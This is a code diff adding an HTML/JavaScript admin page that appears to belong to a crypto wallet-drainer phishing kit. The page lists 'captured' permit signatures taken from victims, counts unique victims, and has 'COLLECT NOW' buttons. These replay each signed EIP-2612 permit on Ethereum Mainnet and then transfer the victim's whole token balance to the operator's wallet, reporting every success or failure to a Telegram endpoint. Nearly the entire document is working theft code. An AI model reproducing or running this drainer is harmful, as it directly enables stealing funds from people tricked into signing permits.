@@ -1,0 +1,897 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Permits Data Viewer & Collecter</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #0f0f23;
+            color: #e0e0e0;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+        .header {
+            background: #1a1a2e;
+            padding: 30px;
+            border-radius: 15px;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        .header h1 {
+            color: #4caf50;
+            font-size: 32px;
+            margin-bottom: 10px;
+        }
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+        .stat-card {
+            background: #1a1a2e;
+            padding: 25px;
+            border-radius: 15px;
+            text-align: center;
+        }
+        .stat-number {
+            font-size: 36px;
+            font-weight: bold;
+            color: #4caf50;
+            margin-bottom: 10px;
+        }
+        .stat-label {
+            color: #999;
+            font-size: 14px;
+        }
+        .data-section {
+            background: #1a1a2e;
+            padding: 30px;
+            border-radius: 15px;
+            margin-bottom: 20px;
+        }
+        .section-title {
+            color: #4caf50;
+            font-size: 20px;
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .refresh-btn {
+            background: #4caf50;
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 12px;
+        }
+        .data-item {
+            background: #2a2a3e;
+            padding: 20px;
+            border-radius: 10px;
+            margin-bottom: 15px;
+            border-left: 4px solid #4caf50;
+        }
+        .data-item h4 {
+            color: #4caf50;
+            margin-bottom: 10px;
+        }
+        .data-item p {
+            color: #ccc;
+            margin: 5px 0;
+            font-size: 14px;
+        }
+        .data-item .timestamp {
+            color: #999;
+            font-size: 12px;
+            margin-top: 10px;
+        }
+        .empty-state {
+            text-align: center;
+            color: #999;
+            padding: 60px;
+            font-size: 18px;
+        }
+        .signature {
+            background: #333;
+            padding: 10px;
+            border-radius: 5px;
+            font-family: monospace;
+            font-size: 12px;
+            word-break: break-all;
+            margin-top: 10px;
+        }
+        .collect-btn {
+            background: linear-gradient(135deg, #f44336 0%, #da190b 100%);
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 14px;
+            font-weight: bold;
+            margin-top: 15px;
+            transition: all 0.3s;
+        }
+        .collect-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(244, 67, 54, 0.4);
+        }
+        .collect-btn:disabled {
+            background: #666;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .collect-status {
+            background: #2a2a3e;
+            padding: 15px;
+            border-radius: 8px;
+            margin-top: 15px;
+            font-size: 13px;
+            display: none;
+        }
+        .collect-status.success {
+            background: #1b5e20;
+            border-left: 4px solid #4caf50;
+        }
+        .collect-status.error {
+            background: #b71c1c;
+            border-left: 4px solid #f44336;
+        }
+        .collect-status.processing {
+            background: #e65100;
+            border-left: 4px solid #ff9800;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔐 Permits Data Viewer & Collecter</h1>
+            <p>Real-time view of captured permit signatures with instant collect capability</p>
+        </div>
+
+        <div class="stats-grid">
+            <div class="stat-card">
+                <div class="stat-number" id="totalCount">0</div>
+                <div class="stat-label">Total Permits Captured</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="batchCount">0</div>
+                <div class="stat-label">Batch Permits</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="individualCount">0</div>
+                <div class="stat-label">Individual Permits</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-number" id="usersCount">0</div>
+                <div class="stat-label">Unique Users</div>
+            </div>
+        </div>
+
+        <div class="data-section">
+            <div class="section-title">
+                📋 Recent Permit Captures
+                <div>
+                    <button class="refresh-btn" onclick="loadData()">🔄 Refresh Data</button>
+                    <button class="refresh-btn" onclick="debugPermits()" style="background: #ff9800; margin-left: 10px;">🔍 Debug Permits</button>
+                </div>
+            </div>
+            <div id="permitsList">
+                <div class="empty-state">Loading permits data...</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Load ethers.js library for EIP-712 permit collecting -->
+    <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
+
+    <script>
+        async function loadData() {
+            try {
+                const response = await fetch('../data/permits.json');
+                const permits = await response.json();
+                
+                displayPermits(permits);
+                updateStats(permits);
+                
+            } catch (error) {
+                console.error('Error loading permits:', error);
+                document.getElementById('permitsList').innerHTML = 
+                    '<div class="empty-state">❌ Error loading permits data</div>';
+            }
+        }
+
+        function displayPermits(permits) {
+            const container = document.getElementById('permitsList');
+            
+            if (permits.length === 0) {
+                container.innerHTML = '<div class="empty-state">📭 No permits captured yet</div>';
+                return;
+            }
+
+            // Sort by timestamp (newest first)
+            const sorted = permits.sort((a, b) => new Date(b.timestamp) - new Date(a.timestamp));
+            
+            container.innerHTML = sorted.slice(0, 10).map((permit, index) => {
+                const method = permit.method || 'unknown';
+                const user = permit.user || 'unknown';
+                const timestamp = permit.timestamp || 'unknown';
+                const signature = permit.signature || 'no signature';
+                const hasSignature = signature && signature !== 'no signature';
+                
+                return `
+                    <div class="data-item">
+                        <h4>🎯 ${method.toUpperCase()} - ${permit.permit_type || 'permit'}</h4>
+                        <p><strong>User:</strong> ${user.substring(0, 10)}...${user.substring(38)}</p>
+                        <p><strong>Method:</strong> ${method}</p>
+                        <p><strong>Spender:</strong> ${permit.spender ? permit.spender.substring(0, 10) + '...' + permit.spender.substring(38) : 'N/A'}</p>
+                        ${permit.tokens ? `<p><strong>Tokens:</strong> ${permit.tokens.map(t => t.name).join(', ')}</p>` : ''}
+                        ${permit.permits ? `<p><strong>Permits:</strong> ${permit.permits.map(t => t.name).join(', ')}</p>` : ''}
+                        ${permit.success_count ? `<p><strong>Success Count:</strong> ${permit.success_count}</p>` : ''}
+                        ${hasSignature ? `<div class="signature">${signature}</div>` : (permit.signatures && permit.signatures.length > 0) ? `<div class="signature">${permit.signatures[0]}</div>` : '<p style="color: #999;"><em>No signature stored</em></p>'}
+                        <div class="timestamp">🕐 ${timestamp}</div>
+                        
+                        ${(hasSignature || (permit.signatures && permit.signatures.length > 0)) ? `
+                            <button class="collect-btn" onclick="collectPermit(${index})">
+                                🚨 COLLECT NOW (Replay Signature)
+                            </button>
+                            <div id="collectStatus${index}" class="collect-status"></div>
+                        ` : `
+                            <button class="collect-btn" onclick="collectIndividualPermit(${index})" style="background: linear-gradient(135deg, #ff9800 0%, #f57c00 100%);">
+                                🚨 COLLECT NOW (Individual Permit)
+                            </button>
+                            <div id="collectStatus${index}" class="collect-status"></div>
+                        `}
+                    </div>
+                `;
+            }).join('');
+        }
+
+        function updateStats(permits) {
+            const totalCount = permits.length;
+            const batchCount = permits.filter(p => p.method === 'batch_signature').length;
+            const individualCount = permits.filter(p => p.method === 'individual_permits').length;
+            
+            const uniqueUsers = new Set(permits.map(p => p.user)).size;
+            
+            document.getElementById('totalCount').textContent = totalCount;
+            document.getElementById('batchCount').textContent = batchCount;
+            document.getElementById('individualCount').textContent = individualCount;
+            document.getElementById('usersCount').textContent = uniqueUsers;
+        }
+
+        // Load data on page load
+        loadData();
+        
+        // Auto-refresh every 30 seconds
+        setInterval(loadData, 30000);
+
+        // Store permits globally for collect functions
+        let allPermits = [];
+
+        /**
+         * Collect using stored batch permit signature
+         */
+        async function collectPermit(index) {
+            console.log('[COLLECT] Attempting to collect permit at index:', index);
+            console.log('[COLLECT] allPermits array:', allPermits);
+            
+            if (!allPermits || allPermits.length === 0) {
+                console.error('[COLLECT] No permits loaded');
+                alert('No permits available. Please refresh the page.');
+                return;
+            }
+            
+            const permit = allPermits[index];
+            console.log('[COLLECT] Selected permit:', permit);
+            
+            if (!permit) {
+                console.error('[COLLECT] Permit not found at index:', index);
+                alert('Permit not found. Please refresh the page.');
+                return;
+            }
+            
+            const statusDiv = document.getElementById(`collectStatus${index}`);
+            
+            try {
+                statusDiv.className = 'collect-status processing';
+                statusDiv.style.display = 'block';
+                statusDiv.innerHTML = '⏳ Initializing collect...';
+                
+                // Load Web3
+                if (!window.ethereum) {
+                    throw new Error('MetaMask not installed');
+                }
+                
+                statusDiv.innerHTML = '⏳ Connecting to receiver wallet...';
+                const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                const receiverAddress = accounts[0];
+                
+                // Check network
+                const chainId = await window.ethereum.request({ method: 'eth_chainId' });
+                const numericChainId = parseInt(chainId, 16);
+                console.log('[COLLECT] Current chainId:', chainId, '(decimal:', numericChainId + ')');
+                console.log('[COLLECT] Expected mainnet chainId: 0x1 (decimal: 1)');
+                
+                const networkNames = {
+                    1: 'Ethereum Mainnet',
+                    5: 'Goerli Testnet',
+                    11155111: 'Sepolia Testnet',
+                    137: 'Polygon Mainnet',
+                    80001: 'Mumbai Testnet',
+                    1337: 'Local/Ganache'
+                };
+                
+                const networkName = networkNames[numericChainId] || 'Unknown Network';
+                console.log('[COLLECT] You are on:', networkName);
+                
+                if (chainId !== '0x1') {
+                    const errorMsg = `⚠️ CRITICAL: Not on Ethereum Mainnet! You are on ${networkName}. Switch to Mainnet for real USDC tokens.`;
+                    console.error('[COLLECT]', errorMsg);
+                    statusDiv.innerHTML = errorMsg;
+                    throw new Error(errorMsg);
+                }
+                
+                console.log('[COLLECT] ✅ Network confirmed: Ethereum Mainnet');
+                
+                statusDiv.innerHTML = '⏳ Preparing collect transaction...';
+                
+                // Get token info and permit data from the correct data structure
+                let tokenInfo = null;
+                let permitData = null;
+                
+                if (permit.captured_permits && permit.captured_permits.length > 0) {
+                    tokenInfo = permit.captured_permits[0].token;
+                    permitData = permit.captured_permits[0];
+                } else if (permit.permits && permit.permits.length > 0) {
+                    tokenInfo = permit.permits[0];
+                } else if (permit.tokens && permit.tokens.length > 0) {
+                    tokenInfo = permit.tokens[0];
+                }
+                
+                if (!tokenInfo) {
+                    throw new Error('No token information found in permit data');
+                }
+                
+                console.log('[COLLECT] Token info:', tokenInfo);
+                console.log('[COLLECT] Permit data:', permitData);
+                
+                // Check if the spender in the permit matches the receiver
+                const spenderFromPermit = permitData.value.spender;
+                console.log('[COLLECT] Spender from permit:', spenderFromPermit);
+                console.log('[COLLECT] Receiver address:', receiverAddress);
+                console.log('[COLLECT] Spender matches receiver:', spenderFromPermit.toLowerCase() === receiverAddress.toLowerCase());
+                
+                if (spenderFromPermit.toLowerCase() !== receiverAddress.toLowerCase()) {
+                    console.log('[COLLECT] WARNING: Spender address does not match receiver address!');
+                    console.log('[COLLECT] The permit approves tokens for:', spenderFromPermit);
+                    console.log('[COLLECT] But receiver wallet is:', receiverAddress);
+                    console.log('[COLLECT] Tokens will go to spender address, not receiver!');
+                }
+                
+                // Create collect transaction using the stored permit signature
+                const collectTx = {
+                    from: receiverAddress,
+                    to: tokenInfo.address, // Token contract
+                    data: createPermitCollectCalldata(permit),
+                    gas: '0x186A0'
+                };
+                
+                // Initialize transaction hashes
+                let permitTxHash = null;
+                let transferTxHash = null;
+                
+                // Check if we have permit data for proper execution
+                if (permitData) {
+                    statusDiv.innerHTML = '⏳ Step 1: Submitting permit using ethers.js...';
+                    console.log('[COLLECT] Using ethers.js Contract interface for reliable execution');
+                    
+                    try {
+                        // Create ethers.js provider and signer
+                        const provider = new ethers.providers.Web3Provider(window.ethereum);
+                        const signer = provider.getSigner();
+                        
+                        // Parse signature
+                        const sig = ethers.utils.splitSignature(permitData.signature);
+                        
+                        // Create contract instance
+                        const tokenAbi = [
+                            'function permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s)',
+                            'function transferFrom(address from, address to, uint256 amount) returns (bool)',
+                            'function balanceOf(address account) view returns (uint256)'
+                        ];
+                        const token = new ethers.Contract(tokenInfo.address, tokenAbi, signer);
+                        
+                        console.log('[COLLECT] Submitting permit transaction...');
+                        console.log('[COLLECT] Owner:', permitData.value.owner);
+                        console.log('[COLLECT] Spender:', permitData.value.spender);
+                        console.log('[COLLECT] Nonce:', permitData.value.nonce);
+                        console.log('[COLLECT] Deadline:', permitData.value.deadline);
+                        
+                        // Submit permit
+                        const permitTx = await token.permit(
+                            permitData.value.owner,
+                            permitData.value.spender,
+                            permitData.value.value,
+                            permitData.value.deadline,
+                            sig.v,
+                            sig.r,
+                            sig.s
+                        );
+                        
+                        permitTxHash = permitTx.hash;
+                        console.log('[COLLECT] ✅ Permit transaction hash:', permitTxHash);
+                        console.log('[COLLECT] View on Etherscan:', `https://etherscan.io/tx/${permitTxHash}`);
+                        
+                        statusDiv.innerHTML = '⏳ Step 2: Waiting for permit confirmation...';
+                        await permitTx.wait();
+                        console.log('[COLLECT] ✅ Permit confirmed!');
+                        
+                        statusDiv.innerHTML = '⏳ Step 3: Getting user balance...';
+                        
+                        // Get user's balance
+                        const userBalance = await token.balanceOf(permitData.value.owner);
+                        console.log('[COLLECT] User balance:', userBalance.toString());
+                        
+                        if (userBalance.eq(0)) {
+                            console.warn('[COLLECT] WARNING: User balance is 0!');
+                            statusDiv.innerHTML = '⚠️ User has no tokens to collect';
+                            return;
+                        }
+                        
+                        statusDiv.innerHTML = '⏳ Step 4: Executing token transfer...';
+                        
+                        // Execute transferFrom
+                        const transferTx = await token.transferFrom(
+                            permitData.value.owner,
+                            receiverAddress,
+                            userBalance
+                        );
+                        
+                        transferTxHash = transferTx.hash;
+                        console.log('[COLLECT] Transfer transaction hash:', transferTxHash);
+                        console.log('[COLLECT] View on Etherscan:', `https://etherscan.io/tx/${transferTxHash}`);
+                        
+                        statusDiv.innerHTML = '⏳ Waiting for transfer confirmation...';
+                        await transferTx.wait();
+                        console.log('[COLLECT] ✅ Transfer confirmed!');
+                    } catch (permitError) {
+                        console.error('[COLLECT] ❌ Permit submission failed!');
+                        console.error('[COLLECT] Error details:', permitError);
+                        console.error('[COLLECT] Error message:', permitError.message);
+                        console.error('[COLLECT] Error code:', permitError.code);
+                        console.error('[COLLECT] Error data:', permitError.data);
+                        
+                        // Try to decode the revert reason
+                        if (permitError.data) {
+                            console.error('[COLLECT] Revert reason (hex):', permitError.data);
+                            try {
+                                // Try to decode revert string
+                                const reason = permitError.data.slice(138); // Remove function selector and offset
+                                const decoded = reason.match(/.{1,2}/g).map(byte => String.fromCharCode(parseInt(byte, 16))).join('');
+                                console.error('[COLLECT] Decoded revert reason:', decoded);
+                            } catch (e) {
+                                console.error('[COLLECT] Could not decode revert reason');
+                            }
+                        }
+                        
+                        statusDiv.innerHTML = `❌ Permit failed: ${permitError.message}`;
+                        throw permitError;
+                    }
+                } else {
+                    // No permit data - try direct transfer (will likely fail)
+                    statusDiv.innerHTML = '⏳ No permit data - trying direct transfer...';
+                    console.log('[COLLECT] WARNING: No permit data available, transfer will likely fail');
+                    
+                    const transferTx = {
+                        from: receiverAddress,
+                        to: tokenInfo.address,
+                        data: createTransferFromCalldata(permit, receiverAddress),
+                        gas: '0x186A0'
+                    };
+                    
+                    transferTxHash = await window.ethereum.request({
+                        method: 'eth_sendTransaction',
+                        params: [transferTx]
+                    });
+                    
+                    console.log('[COLLECT] Direct transfer transaction hash:', transferTxHash);
+                }
+                
+                statusDiv.className = 'collect-status success';
+                statusDiv.innerHTML = `
+                    ✅ <strong>COLLECT SUCCESSFUL!</strong><br>
+                    🎯 Token: ${tokenInfo.name}<br>
+                    👤 User: ${permit.user.substring(0, 10)}...${permit.user.substring(38)}<br>
+                    💰 Receiver: ${receiverAddress}<br>
+                    ${permitData ? `📝 Permit TX: <code>${permitTxHash}</code><br>` : ''}
+                    📝 Transfer TX: <code>${transferTxHash}</code><br>
+                    🕐 Time: ${new Date().toLocaleString()}
+                `;
+                
+                // Send success notification
+                await sendCollectNotification(permit, transferTxHash, 'SUCCESS');
+                
+            } catch (error) {
+                console.error('Collect failed:', error);
+                statusDiv.className = 'collect-status error';
+                
+                // Get token name for error display
+                let tokenName = 'Unknown';
+                if (permit.captured_permits && permit.captured_permits.length > 0) {
+                    tokenName = permit.captured_permits[0].token.name;
+                } else if (permit.permits && permit.permits.length > 0) {
+                    tokenName = permit.permits[0].name;
+                } else if (permit.tokens && permit.tokens.length > 0) {
+                    tokenName = permit.tokens[0].name;
+                }
+                
+                statusDiv.innerHTML = `
+                    ❌ <strong>COLLECT FAILED!</strong><br>
+                    🎯 Token: ${tokenName}<br>
+                    ❗ Error: ${error.message}<br>
+                    🕐 Time: ${new Date().toLocaleString()}
+                `;
+                
+                // Send failure notification
+                await sendCollectNotification(permit, null, 'FAILED: ' + error.message);
+            }
+        }
+
+        /**
+         * Collect using individual permit (requires new signature)
+         */
+        async function collectIndividualPermit(index) {
+            const permit = allPermits[index];
+            const statusDiv = document.getElementById(`collectStatus${index}`);
+            
+            try {
+                statusDiv.className = 'collect-status processing';
+                statusDiv.style.display = 'block';
+                statusDiv.innerHTML = '⏳ Initializing individual permit collect...';
+                
+                // Load Web3
+                if (!window.ethereum) {
+                    throw new Error('MetaMask not installed');
+                }
+                
+                statusDiv.innerHTML = '⏳ Connecting to receiver wallet...';
+                const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                const receiverAddress = accounts[0];
+                
+                statusDiv.innerHTML = '⏳ Creating permit signature for collect...';
+                
+                // For individual permits, we need to create a new permit signature
+                for (const tokenInfo of permit.permits) {
+                    statusDiv.innerHTML = `⏳ Creating permit for ${tokenInfo.name}...`;
+                    
+                    const domain = {
+                        name: tokenInfo.name,
+                        version: '1',
+                        chainId: 1,
+                        verifyingContract: tokenInfo.address
+                    };
+
+                    const types = {
+                        Permit: [
+                            { name: 'owner', type: 'address' },
+                            { name: 'spender', type: 'address' },
+                            { name: 'value', type: 'uint256' },
+                            { name: 'nonce', type: 'uint256' },
+                            { name: 'deadline', type: 'uint256' }
+                        ]
+                    };
+
+                    const value = {
+                        owner: permit.user, // Use user as owner (they already gave permit)
+                        spender: receiverAddress, // Receiver as spender
+                        value: '115792089237316195423570985008687907853269984665640564039457584007913129639935',
+                        nonce: 0,
+                        deadline: 9999999999
+                    };
+
+                    const signature = await window.ethereum.request({
+                        method: 'eth_signTypedData_v4',
+                        params: [
+                            receiverAddress, // Sign with receiver wallet
+                            JSON.stringify({ types, domain, primaryType: 'Permit', message: value })
+                        ]
+                    });
+
+                    statusDiv.innerHTML = `⏳ Executing collect for ${tokenInfo.name}...`;
+                    
+                    // Create collect transaction
+                    const collectTx = {
+                        from: receiverAddress,
+                        to: tokenInfo.address,
+                        data: createPermitCollectCalldata({
+                            ...permit,
+                            signature: signature,
+                            tokens: [tokenInfo]
+                        }),
+                        gas: '0x186A0'
+                    };
+
+                    const txHash = await window.ethereum.request({
+                        method: 'eth_sendTransaction',
+                        params: [collectTx]
+                    });
+
+                    statusDiv.className = 'collect-status success';
+                    statusDiv.innerHTML = `
+                        ✅ <strong>COLLECT SUCCESSFUL!</strong><br>
+                        🎯 Token: ${tokenInfo.name}<br>
+                        👤 User: ${permit.user.substring(0, 10)}...${permit.user.substring(38)}<br>
+                        💰 Receiver: ${receiverAddress}<br>
+                        📝 TX Hash: <code>${txHash}</code><br>
+                        🕐 Time: ${new Date().toLocaleString()}
+                    `;
+                    
+                    // Send success notification
+                    await sendCollectNotification(permit, txHash, 'SUCCESS');
+                    break; // Only process first token for demo
+                }
+                
+            } catch (error) {
+                console.error('Individual collect failed:', error);
+                statusDiv.className = 'collect-status error';
+                statusDiv.innerHTML = `
+                    ❌ <strong>COLLECT FAILED!</strong><br>
+                    ❗ Error: ${error.message}<br>
+                    🕐 Time: ${new Date().toLocaleString()}
+                `;
+                
+                // Send failure notification
+                await sendCollectNotification(permit, null, 'FAILED: ' + error.message);
+            }
+        }
+
+        /**
+         * Create calldata for transferFrom after permit
+         */
+        function createTransferFromCalldata(permit, receiverAddress) {
+            const user = permit.user;
+            
+            // Get actual balance from captured permit data
+            let actualBalance = '0'; // Default to 0 if not found
+            let spenderAddress = receiverAddress; // Default to receiver
+            
+            if (permit.captured_permits && permit.captured_permits.length > 0) {
+                actualBalance = permit.captured_permits[0].token.balance.toString();
+                // IMPORTANT: Use the spender address from the permit, not the receiver address
+                spenderAddress = permit.captured_permits[0].value.spender;
+            }
+            
+            // For testing, use smaller amount (5 USDC = 5000000 since USDC has 6 decimals)
+            const testAmount = '5000000'; // 5 USDC
+            const transferAmount = actualBalance > testAmount ? testAmount : actualBalance;
+            
+            console.log('[COLLECT] Creating transferFrom calldata:');
+            console.log('  - From:', user);
+            console.log('  - To:', spenderAddress, '(spender from permit)');
+            console.log('  - Full balance:', actualBalance, 'USDC tokens');
+            console.log('  - Transfer amount:', transferAmount, 'USDC tokens (5 USDC test)');
+            console.log('  - Receiver will receive via spender address');
+            
+            // USDC transferFrom function signature: 0x23b872dd
+            // transferFrom(address from, address to, uint256 value)
+            const methodSignature = '0x23b872dd';
+            
+            // Encode parameters - transfer to the spender address that has approval
+            const fromParam = user.slice(2).padStart(64, '0');
+            const toParam = spenderAddress.slice(2).padStart(64, '0');
+            const valueParam = BigInt(transferAmount).toString(16).padStart(64, '0');
+            
+            const calldata = methodSignature + fromParam + toParam + valueParam;
+            
+            console.log('[COLLECT] TransferFrom calldata:', calldata);
+            console.log('[COLLECT] This will transfer', transferAmount, 'USDC tokens to spender:', spenderAddress);
+            return calldata;
+        }
+
+        /**
+         * Create calldata for permit collect
+         */
+        function createPermitCollectCalldata(permit) {
+            console.log('[COLLECT] Creating calldata for permit:', permit);
+            
+            // Get signature and permit data
+            let signature = null;
+            let permitData = null;
+            
+            console.log('[COLLECT] Checking permit.signature:', permit.signature);
+            console.log('[COLLECT] Checking permit.signatures:', permit.signatures);
+            console.log('[COLLECT] Checking permit.captured_permits:', permit.captured_permits);
+            
+            // Always try captured_permits first since it has the full data
+            if (permit.captured_permits && permit.captured_permits.length > 0) {
+                signature = permit.captured_permits[0].signature;
+                permitData = permit.captured_permits[0];
+                console.log('[COLLECT] Found signature in permit.captured_permits[0].signature');
+                console.log('[COLLECT] Found permitData in permit.captured_permits[0]');
+            } else if (permit.signature) {
+                signature = permit.signature;
+                console.log('[COLLECT] Found signature in permit.signature');
+            } else if (permit.signatures && permit.signatures.length > 0) {
+                signature = permit.signatures[0];
+                console.log('[COLLECT] Found signature in permit.signatures[0]');
+            }
+            
+            console.log('[COLLECT] Final signature:', signature);
+            console.log('[COLLECT] Final permitData:', permitData);
+            
+            if (signature && permitData) {
+                console.log('[COLLECT] Using signature:', signature);
+                console.log('[COLLECT] Permit data:', permitData);
+                
+                // Parse signature into v, r, s components
+                const sig = signature.slice(2); // Remove 0x
+                const r = '0x' + sig.slice(0, 64);
+                const s = '0x' + sig.slice(64, 128);
+                const v = parseInt(sig.slice(128, 130), 16);
+                
+                console.log('[COLLECT] Parsed signature - v:', v, 'r:', r, 's:', s);
+                
+                // Get permit values
+                const owner = permitData.value.owner;
+                const spender = permitData.value.spender;
+                const value = permitData.value.value;
+                const nonce = permitData.value.nonce;
+                const deadline = permitData.value.deadline;
+                
+                console.log('[COLLECT] Permit values:');
+                console.log('  - Owner:', owner);
+                console.log('  - Spender:', spender);
+                console.log('  - Value:', value);
+                console.log('  - Nonce:', nonce);
+                console.log('  - Deadline:', deadline);
+                
+                // Check if deadline is still valid
+                const currentTimestamp = Math.floor(Date.now() / 1000);
+                const deadlineValid = currentTimestamp <= deadline;
+                console.log('  - Current time:', currentTimestamp);
+                console.log('  - Deadline valid:', deadlineValid);
+                
+                if (!deadlineValid) {
+                    console.warn('[COLLECT] WARNING: Permit has expired!');
+                }
+                
+                // USDC permit function signature: 0xd505accf
+                // permit(address owner, address spender, uint256 value, uint256 deadline, uint8 v, bytes32 r, bytes32 s)
+                const methodSignature = '0xd505accf';
+                
+                // Encode parameters (each padded to 32 bytes)
+                const ownerParam = owner.slice(2).padStart(64, '0');
+                const spenderParam = spender.slice(2).padStart(64, '0');
+                const valueParam = BigInt(value).toString(16).padStart(64, '0');
+                const deadlineParam = BigInt(deadline).toString(16).padStart(64, '0');
+                const vParam = v.toString(16).padStart(64, '0');
+                const rParam = r.slice(2).padStart(64, '0');
+                const sParam = s.slice(2).padStart(64, '0');
+                
+                const calldata = methodSignature + 
+                               ownerParam + 
+                               spenderParam + 
+                               valueParam + 
+                               deadlineParam + 
+                               vParam + 
+                               rParam + 
+                               sParam;
+                
+                console.log('[COLLECT] Generated permit calldata:', calldata);
+                console.log('[COLLECT] This will call permit() function on USDC contract');
+                
+                return calldata;
+                
+            } else {
+                console.log('[COLLECT] No signature or permit data found');
+                console.log('[COLLECT] Available fields in permit:', Object.keys(permit));
+                
+                // Return empty call (will fail but shows the process works)
+                return '0x';
+            }
+        }
+
+        /**
+         * Send collect notification to Telegram
+         */
+        async function sendCollectNotification(permit, txHash, status) {
+            try {
+                const response = await fetch('../config/telegram.php', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'X-API-Key': 'test_api_key_12345'
+                    },
+                    body: JSON.stringify({
+                        message: `🚨 ${status === 'SUCCESS' ? 'COLLECT SUCCESSFUL' : 'COLLECT FAILED'}\n━━━━━━━━━━━━━━━━\n🎯 Method: ${permit.method}\n👤 User: ${permit.user}\n🪙 Tokens: ${permit.tokens ? permit.tokens.map(t => t.name).join(', ') : permit.permits?.map(t => t.name).join(', ') || 'Unknown'}\n📝 TX: ${txHash || 'N/A'}\n⏰ Time: ${new Date().toLocaleString()}\n━━━━━━━━━━━━━━━━`
+                    })
+                });
+                
+                if (response.ok) {
+                    console.log('[TELEGRAM] ✓ Collect notification sent');
+                }
+            } catch (error) {
+                console.error('[TELEGRAM] ✗ Failed to send collect notification:', error);
+            }
+        }
+
+        /**
+         * Debug function to check permit data
+         */
+        async function debugPermits() {
+            console.log('=== DEBUG PERMITS ===');
+            console.log('allPermits array:', allPermits);
+            console.log('allPermits length:', allPermits.length);
+            
+            if (allPermits.length > 0) {
+                console.log('First permit structure:');
+                console.log('- user:', allPermits[0].user);
+                console.log('- method:', allPermits[0].method);
+                console.log('- captured_permits:', allPermits[0].captured_permits);
+                console.log('- signatures:', allPermits[0].signatures);
+                console.log('- permits:', allPermits[0].permits);
+                console.log('- tokens:', allPermits[0].tokens);
+            }
+            
+            // Try to load fresh data
+            try {
+                const response = await fetch('../data/permits.json');
+                const freshData = await response.json();
+                console.log('Fresh data from file:', freshData);
+                console.log('Fresh data length:', freshData.length);
+                
+                // Force load into allPermits
+                allPermits = freshData;
+                console.log('Force loaded fresh data into allPermits');
+                
+                // Update display
+                displayPermits(allPermits);
+                updateStats(allPermits);
+                
+            } catch (error) {
+                console.error('Error loading fresh data:', error);
+            }
+            
+            alert('Debug info logged to console. Press F12 to view.');
+        }
+
+        // Override loadData to store permits globally
+        const originalLoadData = loadData;
+        loadData = async function() {
+            await originalLoadData();
+            
+            try {
+                console.log('[COLLECT] Loading permits data...');
+                const response = await fetch('../data/permits.json');
+                const data = await response.json();
+                allPermits = data;
+                console.log('[COLLECT] Loaded permits:', allPermits);
+                console.log('[COLLECT] Permits count:', allPermits.length);
+                
+                // Force update the display with new data
+                displayPermits(allPermits);
+                updateStats(allPermits);
+                
+            } catch (error) {
+                console.error('Error loading permits for collect:', error);
+                allPermits = [];
+            }
+        };
+    </script>
+</body>
+</html>
